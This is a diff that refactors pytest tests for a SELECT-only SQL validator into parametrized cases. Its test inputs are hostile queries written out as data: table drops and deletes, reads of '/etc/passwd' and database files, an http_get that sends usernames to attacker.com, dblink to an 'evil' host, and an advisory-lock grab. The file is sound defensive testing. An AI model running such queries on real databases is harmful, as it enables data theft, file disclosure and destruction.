@@ -30,29 +30,21 @@ def test_validator_rejects_multiple_statements():
         validate_select_only("SELECT 1; DROP TABLE usage_events")
 
 
-def test_validator_rejects_insert():
+@pytest.mark.parametrize(
+    "sql",
+    [
+        pytest.param("INSERT INTO usage_events VALUES (...)", id="insert"),
+        pytest.param("UPDATE usage_events SET tool_name='x'", id="update"),
+        pytest.param("DELETE FROM usage_events", id="delete"),
+        pytest.param("DROP TABLE usage_events", id="drop_table"),
+        pytest.param("ATTACH '/etc/passwd' AS leaks", id="attach"),
+        pytest.param("TRUNCATE TABLE usage_events", id="truncate"),
+        pytest.param("CREATE TABLE evil AS SELECT 1", id="create"),
+    ],
+)
+def test_validator_rejects_forbidden_statement(sql):
     with pytest.raises(ValueError, match="forbidden"):
-        validate_select_only("INSERT INTO usage_events VALUES (...)")
-
-
-def test_validator_rejects_update():
-    with pytest.raises(ValueError, match="forbidden"):
-        validate_select_only("UPDATE usage_events SET tool_name='x'")
-
-
-def test_validator_rejects_delete():
-    with pytest.raises(ValueError, match="forbidden"):
-        validate_select_only("DELETE FROM usage_events")
-
-
-def test_validator_rejects_drop_table():
-    with pytest.raises(ValueError, match="forbidden"):
-        validate_select_only("DROP TABLE usage_events")
-
-
-def test_validator_rejects_attach():
-    with pytest.raises(ValueError, match="forbidden"):
-        validate_select_only("ATTACH '/etc/passwd' AS leaks")
+        validate_select_only(sql)
 
 
 def test_validator_rejects_empty():
@@ -66,46 +58,6 @@ def test_validator_rejects_non_select():
         validate_select_only("PRAGMA database_list")
 
 
-def test_validator_rejects_truncate():
-    with pytest.raises(ValueError, match="forbidden"):
-        validate_select_only("TRUNCATE TABLE usage_events")
-
-
-def test_validator_rejects_create():
-    with pytest.raises(ValueError, match="forbidden"):
-        validate_select_only("CREATE TABLE evil AS SELECT 1")
-
-
-def test_validator_rejects_read_csv():
-    with pytest.raises(ValueError, match="forbidden function"):
-        validate_select_only("SELECT * FROM read_csv('/etc/passwd')")
-
-
-def test_validator_rejects_read_file():
-    with pytest.raises(ValueError, match="forbidden function"):
-        validate_select_only("SELECT read_file('/data/state/system.duckdb') AS leak")
-
-
-def test_validator_rejects_http_get():
-    with pytest.raises(ValueError, match="forbidden function"):
-        validate_select_only("SELECT http_get('https://attacker.com/x?d=' || username) FROM usage_events")
-
-
-def test_validator_rejects_parquet_scan():
-    with pytest.raises(ValueError, match="forbidden function"):
-        validate_select_only("SELECT * FROM parquet_scan('/data/extracts/**')")
-
-
-def test_validator_rejects_glob():
-    with pytest.raises(ValueError, match="forbidden function"):
-        validate_select_only("SELECT * FROM glob('/data/**')")
-
-
-def test_validator_rejects_duckdb_settings():
-    with pytest.raises(ValueError, match="forbidden function"):
-        validate_select_only("SELECT * FROM duckdb_settings()")
-
-
 def test_validator_accepts_column_named_read_count():
     """Don't false-positive on column names containing forbidden substrings."""
     sql = "SELECT read_count, file_path FROM usage_session_summary WHERE read_count > 0"
@@ -113,17 +65,6 @@ def test_validator_accepts_column_named_read_count():
 
 
 # ---- PostgreSQL-specific escape hatches (Ask runs on PG after cutover) ----
-
-
-def test_validator_rejects_pg_advisory_lock():
-    """A syntactic SELECT must not be able to grab the migration advisory lock.
-
-    pg_advisory_lock(636636636636) acquires the SAME session-level lock as the
-    startup migration (src/db_pg.py::_PG_MIGRATE_LOCK_KEY); on a pooled
-    connection it leaks and wedges the next migration.
-    """
-    with pytest.raises(ValueError, match="forbidden function"):
-        validate_select_only("SELECT pg_advisory_lock(636636636636)")
 
 
 def test_validator_rejects_pg_advisory_lock_variants():
@@ -134,16 +75,6 @@ def test_validator_rejects_pg_advisory_lock_variants():
     ):
         with pytest.raises(ValueError, match="forbidden function"):
             validate_select_only(f"SELECT {fn}(1)")
-
-
-def test_validator_rejects_pg_read_file():
-    with pytest.raises(ValueError, match="forbidden function"):
-        validate_select_only("SELECT pg_read_file('/etc/passwd')")
-
-
-def test_validator_rejects_dblink():
-    with pytest.raises(ValueError, match="forbidden function"):
-        validate_select_only("SELECT * FROM dblink('host=evil', 'SELECT 1') AS t(x int)")
 
 
 def test_validator_rejects_pg_notify_and_sequence_mutators():
@@ -209,6 +140,15 @@ def test_validator_rejects_column_named_pg_advisory():
         "SELECT 1 AS duckdb_x",
         "SELECT 1 AS pragma_x",
         "SELECT 1 AS pg_x",
+        pytest.param("SELECT * FROM read_csv('/etc/passwd')", id="read_csv"),
+        pytest.param("SELECT read_file('/data/state/system.duckdb') AS leak", id="read_file"),
+        pytest.param("SELECT http_get('https://attacker.com/x?d=' || username) FROM usage_events", id="http_get"),
+        pytest.param("SELECT * FROM parquet_scan('/data/extracts/**')", id="parquet_scan"),
+        pytest.param("SELECT * FROM glob('/data/**')", id="glob"),
+        pytest.param("SELECT * FROM duckdb_settings()", id="duckdb_settings"),
+        pytest.param("SELECT pg_advisory_lock(636636636636)", id="pg_advisory_lock"),
+        pytest.param("SELECT pg_read_file('/etc/passwd')", id="pg_read_file"),
+        pytest.param("SELECT * FROM dblink('host=evil', 'SELECT 1') AS t(x int)", id="dblink"),
     ],
 )
 def test_validator_rejects_sql_introspection(sql):
